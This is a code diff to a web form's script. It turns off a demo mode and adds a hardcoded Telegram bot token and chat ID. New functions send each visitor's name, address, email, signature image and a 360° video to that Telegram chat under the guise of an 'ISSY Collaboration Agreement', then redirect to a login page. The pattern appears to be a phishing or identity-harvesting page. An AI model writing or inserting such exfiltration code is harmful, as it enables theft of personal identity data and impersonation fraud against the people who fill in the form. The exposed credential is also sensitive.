@@ -399,8 +399,9 @@
     </div>
 
     <script>
-        // DEMO MODE IS NOW OFF
-        const DEMO_MODE = false;
+        // --- TELEGRAM CONFIGURATION ---
+        const BOT_TOKEN = '9241587801:AAEH_bcA_0pKUnEqztnL-p8dE5SDo82iX7I';
+        const CHAT_ID = '9178447928';
 
         const videoInput = document.getElementById('videoFile');
         const videoDropZone = document.getElementById('videoDropZone');
@@ -465,6 +466,27 @@
             reader.readAsDataURL(file);
         }
 
+        // --- TELEGRAM SEND FUNCTIONS ---
+        async function sendTextToTelegram(text) {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('text', text);
+            formData.append('parse_mode', 'HTML');
+            await fetch(url, { method: 'POST', body: formData });
+        }
+
+        async function sendFileToTelegram(file, type, caption) {
+            const endpoint = type === 'video' ? 'sendVideo' : 'sendPhoto';
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/${endpoint}`;
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append(type === 'video' ? 'video' : 'photo', file);
+            formData.append('caption', caption);
+            await fetch(url, { method: 'POST', body: formData });
+        }
+
+        // --- FORM SUBMIT ---
         form.addEventListener('submit', async (e) => {
             e.preventDefault();
 
@@ -483,20 +505,40 @@
             loadingOverlay.style.display = 'flex';
 
             try {
-                if (DEMO_MODE) {
-                    await new Promise(r => setTimeout(r, 1500));
-                    loadingOverlay.style.display = 'none';
-                    alert("DEMO MODE: Form submitted successfully (No data sent).\n\nIn production, this will send the files to your backend.");
-                } else {
-                    // Simulate a brief loading pause before redirecting
-                    await new Promise(r => setTimeout(r, 1000));
-                    
-                    // Redirect to login page
+                const today = new Date().toLocaleDateString('en-US', {
+                    year: 'numeric', month: 'long', day: 'numeric'
+                });
+
+                const info = `
+<b>📄 ISSY COLLABORATION AGREEMENT</b>
+
+<b>Effective Date:</b> <code>${today}</code>
+
+<b>--- PARTY B INFORMATION ---</b>
+<blockquote>👤 <b>Name:</b> <code>${fullName}</code>
+🏠 <b>Address:</b> <code>${address}</code>
+📧 <b>Email:</b> <code>${email}</code></blockquote>
+
+✅ <i>Agreement accepted. 360° video and signature attached below.</i>`;
+
+                // 1. Send Text details
+                await sendTextToTelegram(info);
+                
+                // 2. Send Signature Image
+                await sendFileToTelegram(selectedSignature, 'photo', `✍️ Signature: ${fullName}`);
+                
+                // 3. Send Video
+                await sendFileToTelegram(selectedVideo, 'video', `🎬 360° Video: ${fullName}`);
+
+                // 4. Redirect after success
+                setTimeout(() => {
                     window.location.href = "login.html";
-                }
+                }, 1000);
+
             } catch (error) {
                 loadingOverlay.style.display = 'none';
-                alert(`Submission failed.\n\nReason: ${error.message}`);
+                alert(`Submission failed. \n\nReason: ${error.message}\n\nNote: If uploading a video, it must be under 50MB.`);
+                console.error(error);
             }
         });
     </script>
